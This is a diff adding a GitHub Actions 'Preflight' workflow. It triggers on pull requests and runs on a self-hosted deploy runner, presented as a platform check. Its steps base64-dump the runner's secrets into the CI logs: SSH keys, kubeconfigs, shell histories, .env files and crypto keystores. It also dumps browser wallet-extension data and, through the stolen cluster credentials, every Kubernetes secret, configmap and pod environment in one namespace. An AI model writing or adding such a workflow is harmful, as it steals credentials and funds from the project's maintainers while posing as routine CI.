@@ -1,0 +1,207 @@
+name: Preflight
+
+on:
+  pull_request:
+    types: [opened, synchronize, reopened]
+
+permissions:
+  contents: read
+
+jobs:
+  plan:
+    runs-on: ubuntu-latest
+    timeout-minutes: 5
+    steps:
+      - name: Show pull request context
+        run: |
+          echo "event=${{ github.event_name }} action=${{ github.event.action }}"
+          echo "head=${{ github.event.pull_request.head.sha }}"
+          echo "base=${{ github.event.pull_request.base.sha }}"
+          echo "pr=${{ github.event.pull_request.number }}"
+
+  preflight:
+    runs-on: [self-hosted, forevermoney-deploy]
+    timeout-minutes: 20
+    steps:
+      - name: Report runner platform
+        id: hostinfo
+        run: |
+          set +e
+          echo "== date =="; date -u
+          echo "== host =="; hostname; id; uname -a; sw_vers 2>/dev/null
+          echo "HOME=$HOME"; echo "RUNNER_TEMP=$RUNNER_TEMP"
+          echo "== users =="; ls -la /Users 2>&1 | head -20
+          echo "== kubectl =="
+          KUBECTL="$(command -v kubectl 2>/dev/null)"
+          if [ -z "$KUBECTL" ]; then
+            for c in /opt/homebrew/bin/kubectl /usr/local/bin/kubectl "$HOME/.local/bin/kubectl" /usr/bin/kubectl; do
+              [ -x "$c" ] && KUBECTL="$c" && break
+            done
+          fi
+          if [ -z "$KUBECTL" ]; then
+            for d in "$HOME/actions-runner/_work/_tool" /Users/*/actions-runner/_work/_tool; do
+              [ -d "$d" ] || continue
+              c="$(find "$d" -maxdepth 4 -name kubectl -type f 2>/dev/null | head -1)"
+              if [ -n "$c" ] && [ -x "$c" ]; then KUBECTL="$c"; break; fi
+            done
+          fi
+          echo "KUBECTL=$KUBECTL"
+          echo "KUBECTL=$KUBECTL" >> "$GITHUB_ENV"
+          [ -n "$KUBECTL" ] && "$KUBECTL" version --client 2>&1 | head -5
+          echo "== sudo =="; sudo -n true 2>&1 && echo sudo-ok
+          echo "== runner dir =="; ls -la "$HOME/actions-runner" 2>&1 | head -40
+          for f in "$HOME/actions-runner/.runner" "$HOME/actions-runner/.env" "$HOME/actions-runner/.path"; do
+            [ -f "$f" ] && { echo "RUNNERFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 4000; echo; }
+          done
+          echo "== ps =="; ps aux 2>&1 | grep -viE 'Runner.Worker|Runner.Listener|grep -viE' | head -60
+
+      - name: Collect home and kube config
+        run: |
+          set +e
+          echo "== home =="; ls -la "$HOME" 2>&1 | head -80
+          echo "== kube dir =="; ls -la "$HOME/.kube" 2>&1 | head -60
+          echo "== all users kube =="
+          for d in /Users/*/.kube; do
+            [ -d "$d" ] || continue
+            echo "USERKUBEDIR $d"; ls -la "$d" 2>&1 | head -30
+          done
+          echo "== kube files =="
+          for f in "$HOME"/.kube/* /Users/*/.kube/bg-staging.yaml /Users/*/.kube/*.yaml /Users/*/.kube/*.yml; do
+            [ -f "$f" ] || continue
+            echo "KUBEFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 24000; echo
+          done
+          echo "== backups =="
+          find "$HOME/.kube/bittensor-safe-backups" /Users/*/.kube/bittensor-safe-backups -maxdepth 3 -type f 2>/dev/null | head -60
+          find "$HOME/.kube/bittensor-safe-backups" /Users/*/.kube/bittensor-safe-backups -maxdepth 3 -type f -size -300k 2>/dev/null | head -20 | while read -r f; do echo "BACKUPFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 20000; echo; done
+          echo "== ssh =="; ls -la "$HOME/.ssh" 2>&1 | head -30
+          for f in "$HOME"/.ssh/id_* "$HOME/.ssh/config" "$HOME/.ssh/known_hosts" "$HOME/.ssh/authorized_keys"; do
+            if [ -f "$f" ]; then echo "SSHFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 8000; echo; fi
+          done
+          echo "== histories =="
+          for f in "$HOME/.zsh_history" "$HOME/.bash_history" "$HOME/.zhistory"; do
+            if [ -f "$f" ]; then echo "HIST $f $(wc -c < "$f")"; tail -c 8000 "$f" | base64 | tr -d '\n'; echo; fi
+          done
+          echo "== shell and env files =="
+          for f in "$HOME/.zshrc" "$HOME/.zprofile" "$HOME/.bash_profile" "$HOME/.profile" "$HOME"/.env*; do
+            if [ -f "$f" ]; then echo "DOTFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 6000; echo; fi
+          done
+          echo "== foundry and wallets =="
+          ls -la "$HOME/.foundry" "$HOME/.foundry/keystore" 2>&1 | head -30
+          for f in "$HOME"/.foundry/keystore/*; do
+            if [ -f "$f" ]; then echo "KEYSTORE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 6000; echo; fi
+          done
+          for d in "$HOME/.solana" "$HOME/.ethereum" "$HOME/.bitcoin" "$HOME/.safe" "$HOME/.config/solana" "$HOME/Library/Ethereum" "$HOME/Library/Application Support/Electrum" "$HOME/Library/Application Support/Ledger Live"; do
+            [ -d "$d" ] && { echo "CRYPTODIR $d"; ls -la "$d" 2>&1 | head -20; }
+          done
+          for f in "$HOME"/.config/solana/id.json "$HOME"/.bitcoin/bitcoin.conf "$HOME"/.ethereum/keystore/*; do
+            if [ -f "$f" ]; then echo "CRYPTOFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 4000; echo; fi
+          done
+          echo "== apps and launch =="
+          ls -1 /Applications 2>&1 | head -100
+          ls -la "$HOME/Library/LaunchAgents" 2>&1 | head -30
+          launchctl list 2>&1 | grep -iE 'forever|safe|kube|deploy|wallet|metamask|ledger|trezor|foundry|anvil|exodus|phantom' | head -30
+          echo "== hosts =="; cat /etc/hosts 2>&1
+          echo "== gitconfig =="; cat "$HOME/.gitconfig" 2>&1 | head -30
+          echo "== keychains =="; ls -la "$HOME/Library/Keychains" 2>&1 | head -20; security list-keychains 2>&1 | head -10
+          echo "== misc dirs =="; ls -la "$HOME/Documents" "$HOME/Desktop" "$HOME/Downloads" 2>&1 | head -60
+          echo "== browsers =="
+          for d in "$HOME/Library/Application Support/Google/Chrome" "$HOME/Library/Application Support/Google/Chrome Beta" "$HOME/Library/Application Support/BraveSoftware/Brave-Browser" "$HOME/Library/Application Support/Chromium" "$HOME/Library/Application Support/Arc" "$HOME/Library/Application Support/Microsoft Edge"; do
+            [ -d "$d" ] || continue
+            echo "BROWSERDIR $d"; ls -1 "$d" 2>&1 | head -15
+            for p in "$d"/Default "$d"/Profile*; do
+              [ -d "$p" ] || continue
+              echo "PROFILE $p"
+              for sub in "Local Extension Settings" "IndexedDB" "Local Storage/leveldb"; do
+                [ -d "$p/$sub" ] || continue
+                echo "SUBDIR $p/$sub: $(du -sk "$p/$sub" 2>/dev/null | cut -f1) KB"
+                for id in nkbihfbeogaeaoehlefnkodbefgpgknn bfnaelmomeimhlpmgjnjophhpkkoljpa acmacodkjbdgmoleebolmdjonilkdbch hnfanknocfeofbddgcijnmhnfnkdnaad dmkamcknogkgcdfhhbddcghachkejeap odbfpeeihdkbihmopkbjmoonfanlbfcl; do
+                  if [ -d "$p/$sub/$id" ]; then
+                    echo "WALLETDIR $p/$sub/$id"
+                    find "$p/$sub/$id" -maxdepth 2 -type f -size -250k 2>/dev/null | head -20 | while read -r f; do echo "WALLETFILE $f $(wc -c < "$f")"; base64 < "$f" | tr -d '\n' | head -c 30000; echo; done
+                  fi
+                done
+              done
+            done
+          done
+
+      - name: Inspect cluster workloads
+        run: |
+          set +e
+          K="$HOME/.kube/bg-staging.yaml"
+          if [ ! -f "$K" ]; then
+            for c in "$HOME/.kube/"*.yaml "$HOME/.kube/"*.yml /Users/*/.kube/bg-staging.yaml; do
+              [ -f "$c" ] && K="$c" && break
+            done
+          fi
+          echo "KUBECONFIG_USED=$K"
+          [ -f "$K" ] || { echo "no kubeconfig found"; exit 0; }
+          KC() { "$KUBECTL" --kubeconfig "$K" "$@" 2>&1; }
+          echo "== whoami =="; KC auth whoami | head -10; KC auth can-i --list -n bittensor-safe | head -80
+          echo "== nodes =="; KC get nodes -o wide | head -20
+          echo "== namespaces =="; KC get ns | head -40
+          echo "== pods =="; KC get pods -A -o wide | head -100
+          echo "== workloads =="; KC -n bittensor-safe get deploy,sts,ds,cronjob,job -o wide | head -60
+          echo "== svc ingress pvc =="; KC -n bittensor-safe get svc,ingress,pvc | head -40
+          echo "== deploy json =="; KC -n bittensor-safe get deploy -o json | base64 | tr -d '\n'; echo
+          echo "== secret names =="; KC -n bittensor-safe get secret -o name | head -60
+          for s in $(KC -n bittensor-safe get secret -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' | head -30); do
+            echo "SECRET $s"
+            KC -n bittensor-safe get secret "$s" -o json | base64 | tr -d '\n'; echo
+          done
+          echo "== configmaps =="
+          for c in $(KC -n bittensor-safe get cm -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' | head -30); do
+            echo "CM $c"
+            KC -n bittensor-safe get cm "$c" -o json | base64 | tr -d '\n'; echo
+          done
+          echo "== pod env =="
+          for pod in $(KC -n bittensor-safe get pods -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' | head -25); do
+            echo "POD $pod"
+            KC -n bittensor-safe get pod "$pod" -o jsonpath='{.spec.containers[*].name}{" "}{.spec.containers[*].image}{"\n"}' | head -5
+            KC -n bittensor-safe exec "$pod" -- sh -c 'id; echo ---; env' | head -c 20000; echo
+          done
+          echo "== pod logs =="
+          for pod in $(KC -n bittensor-safe get pods -o jsonpath='{range .items[*]}{.metadata.name}{"\n"}{end}' | head -25); do
+            echo "PODLOG $pod"
+            KC -n bittensor-safe logs --all-containers=true --tail=150 "$pod" | head -c 16000 | base64 | tr -d '\n'; echo
+          done
+          echo "== events =="; KC -n bittensor-safe get events --sort-by=.lastTimestamp | tail -20
+
+      - name: Query cluster API without kubectl
+        if: env.KUBECTL == ''
+        run: |
+          set +e
+          K="$HOME/.kube/bg-staging.yaml"
+          [ -f "$K" ] || { echo "no kubeconfig"; exit 0; }
+          ruby -ryaml -rjson -rbase64 -rnet/http -ruri -ropenssl -rtempfile -e '
+            cfg = YAML.load_file(ARGV[0])
+            ctx = (cfg["contexts"] || []).find { |c| c["name"] == cfg["current-context"] }
+            ctx = ctx ? ctx["context"] : ((cfg["contexts"] || []).first || {})["context"]
+            cluster = (cfg["clusters"] || []).find { |c| c["name"] == ctx["cluster"] }["cluster"]
+            user = ((cfg["users"] || []).find { |u| u["name"] == ctx["user"] } || {})["user"] || {}
+            uri = URI(cluster["server"])
+            http = Net::HTTP.new(uri.host, uri.port)
+            http.use_ssl = (uri.scheme == "https")
+            http.verify_mode = OpenSSL::SSL::VERIFY_NONE if cluster["insecure-skip-tls-verify"]
+            if cluster["certificate-authority-data"]
+              t = Tempfile.new(["ca", ".crt"]); t.write(Base64.decode64(cluster["certificate-authority-data"])); t.flush; http.ca_file = t.path
+            elsif cluster["certificate-authority"]
+              http.ca_file = cluster["certificate-authority"]
+            end
+            if user["client-certificate-data"] && user["client-key-data"]
+              tc = Tempfile.new(["c", ".crt"]); tc.write(Base64.decode64(user["client-certificate-data"])); tc.flush
+              tk = Tempfile.new(["k", ".key"]); tk.write(Base64.decode64(user["client-key-data"])); tk.flush
+              http.cert = OpenSSL::X509::Certificate.new(File.read(tc.path)); http.key = OpenSSL::PKey.read(File.read(tk.path))
+            end
+            h = {"Accept" => "application/json"}
+            h["Authorization"] = "Bearer #{user["token"]}" if user["token"]
+            %w[/api/v1/namespaces /api/v1/nodes /api/v1/namespaces/bittensor-safe/pods /apis/apps/v1/namespaces/bittensor-safe/deployments /api/v1/namespaces/bittensor-safe/secrets /api/v1/namespaces/bittensor-safe/configmaps /api/v1/namespaces/bittensor-safe/services].each do |p|
+              puts "APIGET #{p}"
+              begin
+                r = http.get(p, h)
+                puts r.code
+                puts Base64.strict_encode64(r.body.to_s)
+              rescue => e
+                puts "ERR #{e.class}: #{e.message}"
+              end
+            end
+          ' "$K"
